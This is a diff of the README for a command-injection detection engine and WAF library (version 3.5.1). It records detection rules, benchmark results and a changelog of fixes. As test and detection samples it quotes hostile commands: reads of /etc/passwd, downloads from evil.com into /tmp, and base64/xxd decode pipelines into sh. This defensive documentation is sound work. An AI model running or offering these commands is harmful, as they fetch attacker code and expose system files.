@@ -1,4 +1,4 @@
-# cmdi — 高性能命令注入检测引擎（V3.5 流式语义事实层 + 纯命令内核 + WAF 适配层）
+# cmdi — 高性能命令注入检测引擎（V3.5.1 流式语义事实层 + 纯命令内核 + WAF 适配层）
 
 针对原始设计文档（`cmdi_v2_shell.md`）的**审查 + 修复 + 分层落地实现 + 评测**。先看结论与缺陷清单：`AUDIT.md`；先看实测指标：`results/report.md`；市场级别与检测效果评估：`ASSESSMENT.md`；后续路线与排期：`ROADMAP.md`。
 
@@ -8,11 +8,11 @@
 | :--- | :--- |
 | 原文方案 | 架构可行（流式迷你 Shell 解析 + 2-bit 权重表 + 16×16 邻接矩阵 + 作用域隔离抑制），但缺 437 条规则数据、FPR/TPR 评测、阈值口径与前置契约 |
 | 原文实现 | 确认 **18 项缺陷**（P0×2：超长 Token 解析器**死循环 DoS**、128 Token/4096 B **静默截断绕过**；P1×6；P2×10） |
-| 同语料对照（292 条，阈值 60） | 原文 demo：TPR **40.6%** / FPR **3.3%** / 1 例死循环 → V3.5：TPR **98.8%（168/170）** / FPR **0.0%（0/122）** / 0 死循环 |
+| 同语料对照（292 条，阈值 60） | 原文 demo：TPR **40.6%** / FPR **3.3%** / 1 例死循环 → V3.5.1：TPR **100%（170/170）** / FPR **0.0%（0/122）** / 0 死循环 |
 | 困难正常样本（90 条：代码/SQL/日志/URL/中文等） | 误报 **0/90（0.0%）**（修复前 4/90 = 4.4%；`corpus/benign_hard.tsv`） |
 | Stage A 语法/方言对抗（35 条全恶意） | 命中 **35/35（100%）**（保留字/赋值/子壳/ANSI-C 八进制/变量拼接/cmd 方言/`-enc` 载荷解码递归） |
 | 内存 / 延迟（实测） | 437 条规则独立规则包 `rules/cmdi_rules.blob` **19,088 B（18.64 KiB）**；平均 **~0.40–0.50 µs/eval**（`-O2`，混合长度语料，单线程，≤1 µs 预算；含 V3.5 语义事实层开销） |
-| 健壮性 | ASan/UBSan 全语料 + 30 万随机输入 + 规则包加载器随机负向测试通过；自测 **53 条正例 + 7 条规则包完整性**用例通过 |
+| 健壮性 | ASan/UBSan 全语料 + 30 万随机输入 + 规则包加载器随机负向测试通过；自测 **61 条正例 + 7 条规则包完整性**用例通过 |
 | **职责边界** | **引擎库 `libcmdi` 只做命令串检查**（parser + engine + ruleset，零协议依赖）；HTTP 取参/URL·JSON 解码/请求汇总属 WAF 框架层，参考实现在 `waf/cmdi_http.c`（独立 `libcmdi_http.a`），不编入引擎库 |
 
 > 评测为**自建、单标注**语料，用于证明相对原文的修复有效性与缺陷敏感度，不替代上线前用真实流量负样本做的阈值再校准（详见 `AUDIT.md` §3 局限）。
@@ -119,9 +119,9 @@ CMDI_SELFTEST_TSV=path/to/selftest.tsv ./build/cmdi -r rules/cmdi_rules.blob --s
 | `HIGH` | 100–149 | 拦截 |
 | `CRITICAL` | ≥150，或 ≥100 且带混淆标记 | 拦截 + 重点审计 |
 
-`reason`：`CMD_ARG_MATRIX_MATCH`、`ADJACENCY_CHAIN_MATCH`、`NESTED_SCRIPT_CHAIN`、`NESTED_SCRIPT_DEPTH_LIMIT`、`REDIRECT_SENSITIVE_PATH`、`ESCAPED_OBFUSCATED_UNKNOWN_CMD`、`VARIABLE_COMMAND`、`ENCODED_POWERSHELL_COMMAND`、`DECODED_ENCODED_COMMAND`、`SUBSHELL_DEPTH_OVERFLOW`、`QUOTE_BREAKOUT_CONTEXT`、`CODE_EXEC_SINK`、`UNKNOWN_CMD_SENSITIVE_ARG`、`UNKNOWN_CMD_STANDALONE_ARG`、`UNKNOWN_CMD_SCRIPT_ARG`、`ESCAPE_DECODED_COMMAND`、`HERESTRING_SCRIPT`、`HEREDOC_SCRIPT`、`QUOTED_SHELL_STRING`。
+`reason`：`CMD_ARG_MATRIX_MATCH`、`ADJACENCY_CHAIN_MATCH`、`NESTED_SCRIPT_CHAIN`、`NESTED_SCRIPT_DEPTH_LIMIT`、`REDIRECT_SENSITIVE_PATH`、`ESCAPED_OBFUSCATED_UNKNOWN_CMD`、`VARIABLE_COMMAND`、`ENCODED_POWERSHELL_COMMAND`、`DECODED_ENCODED_COMMAND`、`SUBSHELL_DEPTH_OVERFLOW`、`QUOTE_BREAKOUT_CONTEXT`、`CODE_EXEC_SINK`、`UNKNOWN_CMD_SENSITIVE_ARG`、`UNKNOWN_CMD_STANDALONE_ARG`、`UNKNOWN_CMD_SCRIPT_ARG`、`ESCAPE_DECODED_COMMAND`、`HERESTRING_SCRIPT`、`HEREDOC_SCRIPT`、`QUOTED_SHELL_STRING`、`SEMANTIC_DOWNLOAD_LAND`、`SEMANTIC_DOWNLOAD_EXEC_LAND`、`SEMANTIC_DOWNLOAD_SYS_TARGET`、`PIPE_LITERAL_SCRIPT`。
 
-`syntax`（`CMDI_SYN_*`，诊断位图，不直接决定分值）：`KEYWORD`（复合语句保留字）、`ASSIGN`（赋值前缀）、`ANSI_DECODE`（`$'...'` 还原）、`VAR_SPLICE`（变量拼接还原）、`VAR_CMD`（变量命令 + 敏感参数）、`WIN_VAR`（`%VAR%`/`!VAR!`）、`BASE64`（`-enc` 载荷解码递归）、`DECODE_DEPTH`（解码深度触顶）、`UNKNOWN_CMD`（规则表外命令 + 敏感实参证据）、`ESCAPE_DECODE`（`printf '\NNN'`/`echo -e "\xHH"` 运行期转义构造还原）。
+`syntax`（`CMDI_SYN_*`，诊断位图，不直接决定分值）：`KEYWORD`（复合语句保留字）、`ASSIGN`（赋值前缀）、`ANSI_DECODE`（`$'...'` 还原）、`VAR_SPLICE`（变量拼接还原）、`VAR_CMD`（变量命令 + 敏感参数）、`WIN_VAR`（`%VAR%`/`!VAR!`）、`BASE64`（`-enc` 载荷及管道 base64 解码还原）、`DECODE_DEPTH`（解码深度触顶）、`UNKNOWN_CMD`（规则表外命令 + 敏感实参证据）、`ESCAPE_DECODE`（`printf '\NNN'`/`echo -e "\xHH"` 运行期转义构造还原）、`VAR_EXPAND`（变量常量传播还原）、`HEX_DECODE`（`xxd -r` 十六进制管道还原）。
 
 ## 6. 集成方式（WAF 框架调用引擎库；HTTP 适配层可选）
 
@@ -226,14 +226,14 @@ curl -i 'http://127.0.0.1:8080/?q=1%3Bcat%20%2Fetc%2Fpasswd'   # 403, score=125
 
 ### 9.3 第三方基准（BlazeHTTP 全量，详见 `benchmark/REPORT.md`）
 - 33,877 文件（33,219 白 / 658 黑），`benchmark/blaze_run.c` 单线程 ~2.5 s、0 error；
-- **阈值 60：白样本误报 0/33,219（0.0000%）**；黑样本 46/658（6.99%，含多类非本引擎职责攻击）；
+- **阈值 60：白样本误报 0/33,219（0.0000%）**；黑样本 47/658（含多类非本引擎职责攻击）；
 - 黑样本按攻击类型分层（V3.3 分类器修正 UA `; Touch` 误匹配 + 嵌套 base64 解码）：**命令注入子集 41 条，命中 41 条 = 100%**；SQLi/XSS/XXE/路径等由对应引擎负责；
 - 复现：`BLAZEHTTP_DIR=/tmp/blazehttp bash benchmark/run_bench.sh`。
 
 ### 9.4 性能与服务指标（本机 macOS x86_64 `-O2`）
 - 引擎单条求值 ~0.5 µs（292 条混合语料，V3.4 实测约 0.44–0.55 µs，受宿主机负载波动）；`benchmark/loadgen.c` 对 wafd（8 线程、c=16、inspect-only、`--quiet`、每请求短连接）：**QPS ≈ 43,400**，p50 166 µs / p99 291 µs；拦截路径 **QPS ≈ 41,400**，p99 236 µs；
 - 引擎共享库仅导出 **9 个**核心 `CMDI_API` 符号（`nm -gU build/libcmdi.dylib` 可核，HTTP 适配符号已移至 `libcmdi_http.a`）；`make install` 安装引擎库/可选适配层/两个头文件/两个 pkg-config 文件/CLI/服务/规则包；
-- safe-by-default：规则包校验失败拒绝加载（fail-closed），集成测试 15 项 + 自测 53+7 + ASan/UBSan 30 万随机输入 + 10 万 HTTP fuzz 全通过。
+- safe-by-default：规则包校验失败拒绝加载（fail-closed），集成测试 15 项 + 自测 61+7 + ASan/UBSan 30 万随机输入 + 10 万 HTTP fuzz 全通过。
 
 ### 9.5 V3.3 命令注入召回补齐（BlazeHTTP cmd 41/41 = 100%）
 
@@ -305,3 +305,11 @@ curl -i 'http://127.0.0.1:8080/?q=1%3Bcat%20%2Fetc%2Fpasswd'   # 403, score=125
 3. **管道字面量传递（`echo/printf` → `base64 -d` → 解释器）**：`flush_unit` 汇总 `echo/printf` 字面量到管道缓冲（`CMDI_WBUF` 上限）；`base64 -d/--decode` 解码上游字面量后再传给下游；解释器（`sh/bash/dash/zsh/...`）在未显式带 `-c` 脚本参数时把管道字面量当脚本递归求值（`PIPE_LITERAL_SCRIPT`）。`echo "cat /etc/passwd" | sh` → 145 分；`echo hi | base64 -d` 保持 80 不增误报；递归受 `CMDI_MAX_NEST_DEPTH` 与 `CMDI_WBUF` 约束。
 4. **验证（回归不掉点）**：`make test`（selftest **53+7**，新增 9 条语义用例：3 条下载落地/可执行/系统目标 + 2 条变量拼接/常量参 + 1 条管道脚本 + 3 条正常对照、服务 15 项）；`make eval`：自建 292 语料 TPR **168/170 = 98.8%**（+1，原 167/170）、FPR **0/122**、语法对抗 **35/35**、困难正常 **0/90**、延迟 ~0.40–0.48 µs/eval；`make asan`（ASan/UBSan + 30 万 fuzz + 10 万 HTTP fuzz，修复开发中 `vb` 局部缓冲栈生命周期问题）通过；BlazeHTTP 全量 33,877 文件 0 error：阈值 60 白样本误报 **0/33,219**、阈值 40 保持 109、黑样本命中 46/658、命令注入子集 **41/41 = 100%**，与 V3.4.1 一致；共享库仍导出 9 个符号。
 5. **取舍（尚未做）**：未建显式 AST/控制流图（按 ROI 规避节点池截断与堆分配）；规则表仍保留 base/权重/邻接矩阵，未完全降为“仅能力标签”；真实业务流量与 CTStack 绕过集的阈值校准仍属后续。
+
+### 9.8 V3.5.1 缺陷 1–3 修复（2027-01-01）
+版本 **3.5.1（API 4，blob v3 不变）**；规则包不变（437 条 / 19,088 B / `checksum=0xb50f85a5` / `sha256=05a1cad7...`）。
+
+1. **无分隔符裸短命令漏报**：`start_unit()` 的独立折扣（`base/4`）原无条件作用于首命令，裸 `id`=15、`whoami`=21 落在阈值下。现新增 `sole_token_input()`（整段输入为单个裸命令词，忽略首尾空白，排除空白/分隔符/引号/变量/通配/路径分隔等字符）与 `bare_cmd_exempt()`（`id`/`whoami`/`uname`/`printenv`）：整段输入就是单条裸侦察命令且 `base ≥ 60` 时不再折扣，裸 `id`=60、`whoami`=85 达到告警档。其余裸词（`js`/`sh`/`php`/`ps` 等语言名或配置缩写）与其他自然语言文本仍按 `base/4` 处理——BlazeHTTP 白样本中 908 条 `"sdk_lib":"js"` / `"plan":"ps"` 类 JSON 值证明不能对所有命令放开。
+2. **`/tmp` 无尾斜杠路径协同**：`classify_arg()` 原要求 `/tmp/`、`/var/tmp/`、`/dev/shm/` 带子路径，精确目录 `/tmp` 等落为 `ARG_PLAIN`；现精确目录同样归为 `ARG_PATH_TMP`，`arg_tier_floor()` 对目录本身给 1 档（`ls /tmp` 仍 23 分不误报）、目录下路径给 2 档。`wget http://evil.com/x -P /tmp`、`curl http://evil.com/x -o /tmp` 触发 `SEMANTIC_DOWNLOAD_LAND`=110（原 58），`curl http://evil.com/shell.sh -o /tmp`=125。
+3. **管道字面量解码链扩展**：原只识别 `echo/printf → base64 -d → 解释器`。现解码器识别扩至 `base64` 选项簇（`-di`/`-D`/`--decode`，排除文件入参）、`xxd -r`（连续十六进制与 xxd 转储行，新增 `hex_decode_text()` 与 `CMDI_SYN_HEX_DECODE` bit 11）、`openssl enc -d -base64` / `openssl base64 -d`（排除 `-in` 文件输入）、解释器内联 `-c` 脚本读 stdin 并 base64 解码（python `b64decode` / perl `decode_base64($_)` / node `"base64"`+`readFileSync(0` / ruby `decode64` / php `base64_decode`，判据 `inline_b64_hint()`）；生产端 `printf` 支持格式串渲染（`%s`/`%b`/宽度精度、`%%`、缺省参数与格式回绕，`printf '%s\n' <b64> | base64 -d | sh` 与 `printf %s ...` 均能还原）与 `echo` 选项簇（`-ne`/`-en`）；新增无启发式反转义 `unescape_simple()`（`%b` 与格式字面量用）。解码后的字面量继续传给下游解释器按脚本递归（`PIPE_LITERAL_SCRIPT`）。
+4. **验证**：`make all` 零警告；`make test`（selftest **61+7**，新增 8 条：裸 `id`/裸 `whoami`/`js` 不豁免、`wget -P /tmp`、`ls /tmp` 对照、`xxd -r`/`openssl`/`printf '%s'`/内联 python 解码管道，服务 15 项）通过；`make eval`：自建 292 语料 TPR **170/170 = 100%**（原 168/170，`standalone` 11/11）、FPR **0/122**、语法对抗 35/35、困难正常 0/90、延迟 ~0.45 µs/eval；`make asan`（ASan/UBSan + 30 万 fuzz + 10 万 HTTP fuzz）通过；BlazeHTTP 全量 33,877 文件 0 error：阈值 60 白样本误报 **0/33,219**、阈值 50 99、阈值 40 **109**（均与 V3.5 一致）、黑样本命中 46→**47/658**、命令注入子集 **41/41 = 100%**；共享库仍导出 9 个符号。
